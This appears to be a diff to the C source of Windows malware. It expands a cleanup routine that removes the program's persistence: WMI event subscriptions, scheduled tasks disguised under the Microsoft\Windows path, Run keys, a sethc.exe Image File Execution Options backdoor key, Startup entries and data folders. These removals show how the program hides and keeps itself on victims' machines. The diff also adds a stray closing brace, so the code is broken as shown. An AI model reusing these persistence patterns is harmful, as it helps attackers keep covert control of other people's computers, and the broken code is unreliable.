@@ -435,18 +435,52 @@ void entry() {
     ExitProcess(0);
 }
 
+#include <wbemcli.h>
+#pragma comment(lib, "ole32")
+#pragma comment(lib, "oleaut32")
+
+static void _wmi_unpersist() {
+    HRESULT ci = CoInitializeEx(0, COINIT_MULTITHREADED);
+    if (FAILED(ci) && ci != RPC_E_CHANGED_MODE) return;
+    IWbemLocator* loc = 0; IWbemServices* s = 0;
+    do {
+        if (FAILED(CoCreateInstance(__uuidof(WbemLocator), 0, CLSCTX_INPROC_SERVER, __uuidof(IWbemLocator), (void**)&loc))) break;
+        BSTR ns = SysAllocString(L"ROOT\\SUBSCRIPTION");
+        HRESULT hr = loc->ConnectServer(ns, 0, 0, 0, 0, 0, 0, &s);
+        SysFreeString(ns);
+        if (FAILED(hr)) break;
+        CoSetProxyBlanket(s, RPC_C_AUTHN_WINNT, RPC_C_AUTHZ_NONE, 0, RPC_C_AUTHN_LEVEL_CALL, RPC_C_IMP_LEVEL_IMPERSONATE, 0, EOAC_NONE);
+        WCHAR tid[96], pp[4][176];
+        lstrcpyW(tid, ID_SVC); lstrcatW(tid, L"_t");
+        lstrcpyW(pp[0], L"__FilterToConsumerBinding.Filter=\"__EventFilter.Name=\\\""); lstrcatW(pp[0], tid); lstrcatW(pp[0], L"\\\"\",Consumer=\"CommandLineEventConsumer.Name=\\\""); lstrcatW(pp[0], tid); lstrcatW(pp[0], L"\\\"\"");
+        lstrcpyW(pp[1], L"CommandLineEventConsumer.Name=\""); lstrcatW(pp[1], tid); lstrcatW(pp[1], L"\"");
+        lstrcpyW(pp[2], L"__EventFilter.Name=\""); lstrcatW(pp[2], tid); lstrcatW(pp[2], L"\"");
+        lstrcpyW(pp[3], L"__IntervalTimerInstruction.TimerId=\""); lstrcatW(pp[3], tid); lstrcatW(pp[3], L"\"");
+        for (int i = 0; i < 4; i++) { BSTR b = SysAllocString(pp[i]); if (b) { s->DeleteInstance(b, 0, 0, 0); SysFreeString(b); } }
+    } while (0);
+    if (s) s->Release();
+    if (loc) loc->Release();
+    if (SUCCEEDED(ci)) CoUninitialize();
+}
+
 static void _build_disarm(WCHAR* cl) {
     wsprintfW(cl,
         L"cmd.exe /c schtasks /Delete /F /TN \"\\Microsoft\\Windows\\%s\" >nul 2>&1 & "
         L"schtasks /Delete /F /TN \"\\Microsoft\\Windows\\%s\" >nul 2>&1 & "
+        L"schtasks /Delete /F /TN \"\\Microsoft\\Windows\\%s2\" >nul 2>&1 & "
         L"reg delete \"HKCU\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\" /v %s /f >nul 2>&1 & "
         L"reg delete \"HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\" /v %s /f >nul 2>&1 & "
-        L"del /f /q \"%%ProgramData%%\\%s\\.done\" >nul 2>&1",
-        ID_SVC, ID_GUARD, ID_SVC, ID_SVC);
+        L"reg delete \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Image File Execution Options\\sethc.exe\" /f >nul 2>&1 & "
+        L"del /f /q \"%%APPDATA%%\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\%s\" >nul 2>&1 & "
+        L"del /f /q \"%%ProgramData%%\\%s\\.done\" >nul 2>&1 & "
+        L"rmdir /s /q \"%%LOCALAPPDATA%%\\%s\" >nul 2>&1 & "
+        L"rmdir /s /q \"%%ProgramData%%\\%s\" >nul 2>&1",
+        ID_SVC, ID_GUARD, ID_GUARD, ID_SVC, ID_SVC, ID_DROP, ID_SVC, ID_SVC, ID_SVC);
+}
 }
 
 static void _unpersist() {
-    WCHAR cl[1024];
+    WCHAR cl[2048];
     _build_disarm(cl);
     STARTUPINFOW si = { sizeof(si) };
     PROCESS_INFORMATION pi;
@@ -455,4 +489,5 @@ static void _unpersist() {
         CloseHandle(pi.hProcess);
         CloseHandle(pi.hThread);
     }
+    _wmi_unpersist();
 }
